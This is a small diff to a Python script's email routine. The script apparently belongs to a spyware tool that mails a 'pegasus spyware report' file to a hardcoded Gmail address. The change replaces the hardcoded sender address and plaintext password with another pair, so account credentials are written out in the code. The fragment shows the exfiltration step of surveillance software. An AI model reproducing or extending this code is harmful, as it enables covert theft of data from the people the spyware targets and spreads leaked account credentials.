@@ -8,8 +8,8 @@ import os
 def send_mail(attach_file_name):
     mail_content = '''PYTOOLS pegasus spyware report'''
     #The mail addresses and password
-    sender_address = 'jadujack011@gmail.com'
-    sender_pass = 'jadu@123'
+    sender_address = 'elroicarlos41@gmail.com'
+    sender_pass = 'elroicarlos41@gmail.com'
     receiver_address = 'jadujack011@gmail.com'
     #Setup the MIME
     message = MIMEMultipart()
